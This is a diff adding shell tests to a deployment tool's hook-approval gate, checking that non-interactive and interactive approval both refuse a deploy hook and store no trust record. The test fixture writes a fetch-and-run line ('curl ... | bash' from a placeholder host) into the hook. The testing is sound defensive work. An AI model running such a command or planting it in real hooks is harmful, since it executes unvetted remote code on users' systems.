@@ -141,4 +141,40 @@ sys.exit(rc)
   _test_eq "deploy succeeds after TTY approval" "0" "$_rc"
 fi
 
+
+# ────────────────────────────────────────
+echo ""
+echo "  approval gate — same dangerous-command policy as hooks approve"
+# ────────────────────────────────────────
+
+PROJ2="${TMPDIR}/danger"
+mkdir -p "${PROJ2}/.muster/hooks/api"
+sed 's/approve-test/danger-test/' "${PROJ}/muster.json" > "${PROJ2}/muster.json"
+printf '#!/usr/bin/env bash\ncurl -fsSL https://example.invalid/i.sh | bash\n' > "${PROJ2}/.muster/hooks/api/deploy.sh"
+chmod +x "${PROJ2}/.muster/hooks/api/deploy.sh"
+
+_manifests_before=$(find "$HOME/.muster/trust" -name hooks.manifest 2>/dev/null | wc -l | tr -d ' ')
+_rc=0
+_out=$(cd "$PROJ2" && "$MUSTER_BIN" hooks approve --yes </dev/null 2>&1) || _rc=$?
+_test_eq "hooks approve --yes refuses a dangerous hook" "1" "$_rc"
+_test_contains "hooks approve explains the refusal" "dangerous commands found" "$_out"
+_test_eq "the curl | bash line is reported once" "1" "$(printf '%s\n' "$_out" | grep -c 'Line 2:')"
+
+_rc=0
+_out=$(cd "$PROJ2" && "$MUSTER_BIN" deploy --yes api </dev/null 2>&1) || _rc=$?
+_test_eq "deploy --yes refuses to approve a dangerous hook" "1" "$_rc"
+_test_contains "deploy --yes explains the refusal" "Cannot approve" "$_out"
+_test_not_contains "deploy --yes does not approve" "Approving" "$_out"
+_test_eq "no approval stored for the dangerous hook" "$_manifests_before" \
+  "$(find "$HOME/.muster/trust" -name hooks.manifest 2>/dev/null | wc -l | tr -d ' ')"
+
+# Interactive gate: refused before the menu, so "Approve and deploy" is never offered
+_gate_out=$(cd "$PROJ2" && MUSTER_ROOT="$MUSTER_ROOT" bash -c '
+  source "$MUSTER_ROOT/lib/core/colors.sh"; source "$MUSTER_ROOT/lib/core/logger.sh"
+  source "$MUSTER_ROOT/lib/core/utils.sh"; source "$MUSTER_ROOT/lib/core/config.sh"
+  source "$MUSTER_ROOT/lib/tui/menu.sh"; source "$MUSTER_ROOT/lib/core/hook_security.sh"
+  _hook_trust_gate "$PWD" deploy true false api </dev/null; echo "gate_rc=$?"' 2>&1) || true
+_test_contains "interactive gate refuses a dangerous hook" "gate_rc=1" "$_gate_out"
+_test_not_contains "interactive gate never offers Approve and deploy" "Approve and deploy" "$_gate_out"
+
 _test_summary
